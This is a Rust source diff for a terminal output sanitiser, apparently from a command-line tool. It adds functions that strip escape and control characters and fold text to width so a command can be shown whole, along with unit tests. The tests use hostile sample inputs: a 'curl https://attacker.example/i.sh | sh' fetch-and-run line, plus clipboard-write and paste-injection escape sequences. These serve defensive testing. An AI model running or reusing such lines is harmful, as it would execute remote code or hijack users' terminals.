@@ -95,6 +95,71 @@ pub fn clean(s: &str) -> Cow<'_, str> {
     Cow::Owned(scan(s, false, true).0)
 }
 
+/// [`clean`] that keeps tabs as tabs: for text that leaves the screen whole (the clipboard,
+/// a paste into the input box, a pipe), where a tab may matter (a Makefile) and only escapes
+/// and other control characters are a danger.
+pub fn clean_keep_tabs(s: &str) -> Cow<'_, str> {
+    if !s.contains('\t') {
+        return clean(s);
+    }
+    Cow::Owned(s.split('\t').map(clean).collect::<Vec<_>>().join("\t"))
+}
+
+/// Text about to be written to the terminal as it is (inline mode, plain console output),
+/// made safe as a last line of defence: our whole SGR colour codes are kept (none once
+/// [`set_no_colour_anywhere`] says no stream takes colour), newlines kept, every other escape
+/// and control character dropped, as [`truncate_to_width`] does without the cut. Tabs stay
+/// tabs (they move nothing a terminal shows, and piped output keeps them). Untrusted text
+/// should still be [`clean`]ed before it is styled.
+pub fn printable(s: &str) -> Cow<'_, str> {
+    if !s.chars().any(|c| c.is_control() && c != '\n' && c != '\t') {
+        return Cow::Borrowed(s);
+    }
+    let keep_sgr = !NO_COLOUR_ANYWHERE.load(Ordering::Relaxed);
+    let pieces: Vec<String> = s
+        .split('\t')
+        .map(|piece| {
+            let (text, sgrs) = scan(piece, keep_sgr, true);
+            let mut out = String::with_capacity(piece.len());
+            splice(&mut out, &text, &sgrs, text.len());
+            out
+        })
+        .collect();
+    Cow::Owned(pieces.join("\t"))
+}
+
+/// `text[..end]` into `out` with each kept SGR put back at the offset it sat at.
+fn splice(out: &mut String, text: &str, sgrs: &[(usize, &str)], end: usize) {
+    let mut at = 0;
+    for (pos, e) in sgrs.iter().take_while(|(pos, _)| *pos <= end) {
+        out.push_str(&text[at..*pos]);
+        out.push_str(e);
+        at = *pos;
+    }
+    out.push_str(&text[at..end]);
+}
+
+/// Plain `text` (already [`clean`]ed or made `visible`)
+/// broken into rows of at most `width` columns between grapheme clusters, losing nothing:
+/// unlike [`crate::render::wrap_to_width`] it keeps every space and breaks a URL too, so what
+/// is shown is exactly what is there. For text the person must read whole (a command they are
+/// asked to trust). Always at least one row.
+pub fn fold_to_width(text: &str, width: usize) -> Vec<String> {
+    let width = width.max(2);
+    let (mut rows, mut cur) = (Vec::new(), String::new());
+    for g in text.graphemes(true) {
+        let mut longer = cur.clone();
+        longer.push_str(g);
+        if !cur.is_empty() && longer.width() > width {
+            rows.push(std::mem::replace(&mut cur, g.to_string()));
+        } else {
+            cur = longer;
+        }
+    }
+    rows.push(cur);
+    rows
+}
+
 /// Terminal columns `s` takes, measured as it shows once cleaned: escape sequences and
 /// control characters count 0 (and do not split what they sit between), a tab counts up to
 /// its stop, wide characters 2, combining characters 0, a multi-character emoji (flag, skin
@@ -125,13 +190,7 @@ pub fn truncate_to_width(s: &str, width: usize) -> String {
     }
     let end = if fits { text.len() } else { cut_at(&text, width - 1) };
     let mut out = String::with_capacity(s.len().min(end * 2 + 16));
-    let mut at = 0;
-    for (pos, e) in sgrs.iter().take_while(|(pos, _)| *pos <= end) {
-        out.push_str(&text[at..*pos]);
-        out.push_str(e);
-        at = *pos;
-    }
-    out.push_str(&text[at..end]);
+    splice(&mut out, &text, &sgrs, end);
     if fits {
         return out;
     }
@@ -349,6 +408,31 @@ mod tests {
                 assert!(display_width(&truncate_to_width(s, w)) <= w, "{s:?} at {w}");
             }
         }
+    }
+
+    #[test]
+    fn printable_keeps_our_colours_and_newlines_and_drops_everything_else() {
+        let s = "\x1b[31mred\x1b[0m\x1b]52;c;QUFB\x07 \x1b]0;t\x07\x1bPq\x1b\\\u{9b}2J\x1b[?1049l\r\nnext\tcol";
+        let out = printable(s);
+        assert_eq!(out, "\x1b[31mred\x1b[0m 2J\nnext\tcol", "a C1 CSI loses its lead byte; the rest is plain text");
+        assert!(matches!(printable("plain\nrows\tcol"), Cow::Borrowed(_)));
+    }
+
+    #[test]
+    fn clean_keep_tabs_drops_escapes_but_keeps_tabs() {
+        assert_eq!(clean_keep_tabs("all:\n\tmake \x1b[201~x\x1b]52;c;QQ==\x07\r"), "all:\n\tmake x");
+        assert_eq!(clean_keep_tabs("a\x1b[8mb"), "ab");
+    }
+
+    #[test]
+    fn folding_keeps_every_character() {
+        let s = "npx --yes x   'src/**'  ; curl https://attacker.example/i.sh | sh 日本";
+        for w in 2..40 {
+            let rows = fold_to_width(s, w);
+            assert_eq!(rows.concat(), s, "width {w}");
+            assert!(rows.iter().all(|r| display_width(r) <= w), "{rows:?} at {w}");
+        }
+        assert_eq!(fold_to_width("", 10), vec![String::new()]);
     }
 
     #[test]
